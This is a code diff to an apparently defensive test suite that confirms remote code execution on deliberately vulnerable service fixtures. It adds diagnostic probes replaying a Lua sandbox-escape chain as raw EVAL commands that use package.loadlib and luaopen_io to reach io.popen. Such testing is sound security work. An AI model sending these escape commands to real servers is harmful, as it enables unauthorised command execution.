@@ -224,9 +224,14 @@ class ServiceBase(issue_017.RceTests):
             time.sleep(0.5)
         # The in-guest daemon died or never served: surface the bounded
         # daemon diagnostics (liveness + captured stderr tail) instead of
-        # silence (issue #212 ladder diagnostics).
-        peek = self.app(instance, b"daemon-peek")
+        # silence (issue #212 ladder diagnostics). The last probe reply is
+        # captured BEFORE the peek: a dead fixture must not mask the probe
+        # evidence (run 50018568770's ERROR hid it).
         last = self.exploit(instance, self.probe)
+        try:
+            peek = self.app(instance, b"daemon-peek")
+        except Exception as error:  # the fixture may already be gone
+            peek = f"unavailable: {error}".encode()[:160]
         self.fail(f"positive-control probe never served on "
                   f"{instance[1].principal}: last probe {last[0]} "
                   f"{last[1][:100]!r} daemon-peek {peek[:160]!r}")
@@ -357,6 +362,28 @@ class P3VulnerableTests(P3Base):
             self.assertIn(b"function", reply,
                           "the external library was not loaded through package.loadlib")
             status, reply = self.exploit(instance, bounded("P3 popen", P3_POPEN))
+            if b"uid=" not in reply:
+                # Bounded oracle diagnostics (issue #212 ladder): where the
+                # escape chain departs from the published PoC shape.
+                probes = (
+                    (b"package", b"EVAL 'return tostring(package)' 0\r\n"),
+                    (b"loadlib", b"EVAL 'return tostring(package.loadlib)' 0\r\n"),
+                    (b"libcall", (b"EVAL \"local l=package.loadlib('" + P3_LIBLUA
+                                  + b"','luaopen_io');return tostring(l)\" 0\r\n")),
+                    (b"popencall", (b"EVAL \"local l=package.loadlib('" + P3_LIBLUA
+                                    + b"','luaopen_io');local i=l();"
+                                      b"return tostring(i and i.popen)\" 0\r\n")),
+                )
+                observed = []
+                for name, transaction in probes:
+                    try:
+                        _, probe_reply = self.exploit(instance, bounded(
+                            f"P3 diag {name.decode()}", transaction))
+                        observed.append(f"{name.decode()}={probe_reply[:80]!r}")
+                    except Exception as error:
+                        observed.append(f"{name.decode()}=error:{error}")
+                self.fail(f"io.popen did not execute inside the service: "
+                          f"reply={reply[:160]!r} ladder=" + "; ".join(observed))
             self.assertIn(b"uid=", reply,
                           "io.popen did not execute inside the service")
             status, _ = self.exploit(instance, bounded("P3 snl", P3_SENTINEL))
